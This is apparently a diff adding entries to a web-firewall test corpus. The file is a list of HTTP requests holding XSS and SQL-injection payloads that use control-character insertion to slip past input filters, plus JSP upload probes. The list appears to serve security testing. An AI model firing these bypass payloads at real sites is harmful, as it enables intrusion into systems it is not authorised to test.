@@ -6155,3 +6155,23 @@ POST /upload header="Content-Type: application/json" body="{\"filename\":\"evil.
 POST /upload header="Content-Type: application/json" body="{\"filename\":\"lib.so\"}"
 POST /upload header="Content-Type: application/x-www-form-urlencoded" body="data=%3C%25+out.print(1)%3B+%25%3E"
 POST /upload header="Content-Type: application/x-www-form-urlencoded" body="data=%3C%25@+page+import=%22java.io.*%22+%25%3E"
+
+# --- Control-character normalization differential bypasses (2026-12-15 Shannon pentest) ---
+# Non-whitespace ASCII control bytes (0x01-0x08, 0x0b-0x0c, 0x0e-0x1f, 0x7f) inserted
+# between or inside HTML/SQL/URL tokens exploit origins that strip or space-replace them.
+GET /search?q=%3Cimg%20src%3Dx%20onerror%01%3Dalert(1)%3E
+GET /search?q=%3Cimg%20src%3Dx%20onerror%7f%3Dalert(1)%3E
+GET /search?q=%3Cimg%01src%3Dx%01oncustom%01%3D1%3E
+GET /search?q=%3Cimg%20src%3Dx%20onerr%01or%3Dalert(1)%3E
+GET /search?q=%3Cimg%20src%3Dx%20onerror%26%231%3B%3Dalert(1)%3E
+GET /search?q=%3C%01script%3Ealert(1)%3C/script%3E
+GET /search?q=%3Cscr%01ipt%3Ealert(1)
+GET /search?q=%3Cset%20attributeName%01%3Donerror%3E
+GET /items?id=1%20UNION%01SELECT%201
+GET /items?id=1%20UNI%01ON%20SEL%01ECT%201
+GET /search?q=plain%01probe
+GET /search?q=plain%2501probe
+GET /search?q=plain%26%231%3Bprobe
+POST /search header="Content-Type: application/json" body="{\"q\":\"<img src=x onerror\\u0001=alert(1)>\"}"
+POST /search header="Content-Type: application/json" body="{\"q\":\"<scr\\u0002ipt>alert(1)</script>\"}"
+GET /search header="Cookie: q=%3Cimg%20src%3Dx%20onerror%01%3Dalert(1)%3E"
